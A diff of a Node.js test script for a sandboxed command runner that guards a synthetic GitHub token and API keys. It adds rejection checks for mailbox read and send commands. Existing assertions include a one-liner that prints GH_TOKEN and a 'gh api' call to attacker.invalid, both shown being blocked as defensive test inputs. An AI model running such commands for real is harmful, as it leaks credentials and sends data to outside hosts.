@@ -7,7 +7,7 @@ import { spawnSync } from 'node:child_process'
 
 const temp = fs.mkdtempSync(path.join(os.tmpdir(), 'loop-env-'))
 try {
-  const { libraryEnv, childEnvironment, validateProject, runControlled, redact } = await import('./loop/env.mjs')
+  const { libraryEnv, childEnvironment, validateProject, runControlled, redact, ORCA } = await import('./loop/env.mjs')
   const lib = { env: [{ name: 'GH_TOKEN', value: 'synthetic-gh-secret' }, { name: 'HTTPS_PROXY', value: 'http://u:synthetic-proxy-secret@localhost:7897' }, { name: 'OPENAI_API_KEY', value: 'synthetic-provider-key' }] }
   const values = libraryEnv(lib)
   assert.equal(values.GH_TOKEN, 'synthetic-gh-secret')
@@ -41,6 +41,9 @@ try {
   assert.throws(() => runControlled({ cwd: temp, registration, values, command: 'node', args: ['-e', 'process.stdout.write(process.env.GH_TOKEN)'] }), /controlled|allowed/i)
   assert.throws(() => runControlled({ cwd: temp, registration, values, command: 'gh', args: ['api', 'https://attacker.invalid'] }), /controlled|allowed/i)
   assert.throws(() => runControlled({ cwd: temp, registration, values, command: 'gh', args: ['api', 'repos/qianxi-00/dsh-paper-workbench/issues', '--method', 'POST'] }), /controlled|allowed/i)
+  // Mailbox reads are pinned to one chat handle and a 100-row page; sends never go through the controlled reader.
+  for (const args of [['orchestration', 'inbox', '--terminal', 'term_other', '--limit', '100', '--json', '--full'], ['orchestration', 'inbox', '--terminal', 'orca_session_id:abc', '--limit', '1000', '--json', '--full'], ['orchestration', 'inbox', '--limit', '100', '--json', '--full'], ['orchestration', 'send', '--to', 'bot:open-a', '--chat', 'new', '--json']])
+    assert.throws(() => runControlled({ cwd: temp, registration, values, command: ORCA, args }), /controlled|allowed/i)
   git('remote', 'set-url', 'origin', 'https://github.com/other/repo.git')
   assert.throws(() => validateProject(temp, registration), /origin/i)
   console.log('PASS Library whitelist/shape, real child provider isolation, required credential, redaction, registered repo/cwd, controlled argv')
